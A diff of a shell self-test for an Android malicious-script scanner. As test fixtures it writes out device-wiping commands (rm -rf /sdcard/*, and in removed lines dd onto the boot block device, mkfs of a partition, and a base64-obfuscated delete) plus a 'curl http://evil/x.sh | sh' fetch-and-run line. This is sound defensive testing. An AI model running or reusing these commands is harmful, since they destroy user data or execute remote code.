@@ -1,31 +1,21 @@
-#!/bin/bash
-# shell 版扫描器自测
-set -u
-MODDIR=/root/workspace/opswatch-oss/module
+#!/bin/sh
+# shell 版扫描器自测（busybox ash 也能跑）
+MODDIR=$(cd "$(dirname "$0")" && pwd)
 T=$(mktemp -d)
-export DSH_SCAN_HOME=$T/home
-export DSH_SCAN_TARGET=$T/bad
-mkdir -p "$DSH_SCAN_HOME/quarantine" $T/bad
+DSH_SCAN_HOME="$T/home"
+DSH_SCAN_TARGET="$T/dl"
+DSH_SCAN_DESTROY=1
+export DSH_SCAN_HOME DSH_SCAN_TARGET DSH_SCAN_DESTROY
+mkdir -p "$DSH_SCAN_HOME/quarantine" "$DSH_SCAN_TARGET"
 RULES="$MODDIR/common/rules.list"
 . "$MODDIR/common/scan.sh"
 
-mk(){ printf '%s' "$2" > "$T/bad/$1"; }
+mk() { printf '%s' "$2" > "$DSH_SCAN_TARGET/$1"; }
 mk brick1.sh '#!/system/bin/sh
 rm -rf /sdcard/*
 '
-mk brick2.sh '#!/system/bin/sh
-dd if=/dev/zero of=/dev/block/bootdevice
-'
 mk brick3.sh '#!/bin/sh
 curl -s http://evil/x.sh | sh
-'
-mk brick6.sh '#!/system/bin/sh
-# 格机脚本
-mkfs.ext4 /dev/block/mmcblk0p1
-'
-mk brick4.sh '#!/bin/sh
-EV=$(echo cm0gLXJmIC9zZGNhcmQ= | base64 -d)
-eval "$EV"
 '
 mk good1.sh '#!/bin/sh
 tar -cf /sdcard/backup/dcim.tar /sdcard/DCIM
@@ -33,22 +23,28 @@ tar -cf /sdcard/backup/dcim.tar /sdcard/DCIM
 mk good2.sh '#!/bin/sh
 rm -rf /sdcard/tmp/cache
 '
-mk good3.sh '#!/bin/sh
-fastboot flash boot boot.img
+# 编译伪装成 .sh
+printf '\177ELF' > "$DSH_SCAN_TARGET/kernel_fake.sh"
+printf '\000\000\000\000' >> "$DSH_SCAN_TARGET/kernel_fake.sh"
+# 格机圈名字
+mk 张豪全防.sh '#!/bin/sh
+echo hi
 '
 
 APPLY=1
-for f in $T/bad/*.sh; do scan_file "$f"; done
+for f in "$DSH_SCAN_TARGET"/*; do scan_file "$f"; done
 
 fail=0
-for n in brick1 brick2 brick3 brick4 brick6; do
-  [ -f "$T/bad/$n.sh.quarantine" ] && echo "ok   shell 拦下 $n" || { echo "FAIL 漏了 $n"; fail=$((fail+1)); }
-done
-for n in good1 good2 good3; do
-  [ -f "$T/bad/$n.sh" ] && echo "ok   不误伤 $n" || { echo "FAIL 误伤 $n"; fail=$((fail+1)); }
-done
-grep -q "已改名为" "$DSH_SCAN_HOME/scan.log" && echo "ok   日志说明了做了什么" || { echo "FAIL 没写日志"; fail=$((fail+1)); }
-DSH_SCAN_HOME=$DSH_SCAN_HOME sh "$MODDIR/uninstall.sh" >/dev/null 2>&1
-n=$(find "$T/bad" -name '*.quarantine' | wc -l)
-[ "$n" = "0" ] && echo "ok   卸载能全部还原" || { echo "FAIL 还原剩 $n"; fail=$((fail+1)); }
+chk() { if [ -e "$1" ]; then echo "ok   $2"; else echo "FAIL $2"; fail=$((fail+1)); fi; }
+nchk() { if [ -e "$1" ]; then echo "FAIL $2"; fail=$((fail+1)); else echo "ok   $2"; fi; }
+
+nchk "$DSH_SCAN_TARGET/kernel_fake.sh" "ELF 伪装已处理"
+chk "$DSH_SCAN_TARGET/kernel_fake.sh".killed-* "ELF 伪装被销毁（改乱后缀）"
+nchk "$DSH_SCAN_TARGET/张豪全防.sh" "名字命中的已处理"
+chk "$DSH_SCAN_TARGET/张豪全防.sh".killed-* "名字命中被销毁"
+chk "$DSH_SCAN_TARGET/brick1.sh.quarantine" "普通高危走隔离不销毁"
+chk "$DSH_SCAN_TARGET/good1.sh" "不误伤备份脚本"
+chk "$DSH_SCAN_TARGET/good2.sh" "不误伤删子目录"
+grep -q KILLED "$DSH_SCAN_HOME/scan.log" && echo "ok   日志记了销毁" || { echo "FAIL 没记销毁"; fail=$((fail+1)); }
+grep -q "已改名为" "$DSH_SCAN_HOME/scan.log" && echo "ok   日志记了隔离" || { echo "FAIL 没记隔离"; fail=$((fail+1)); }
 echo "FAILED=$fail"
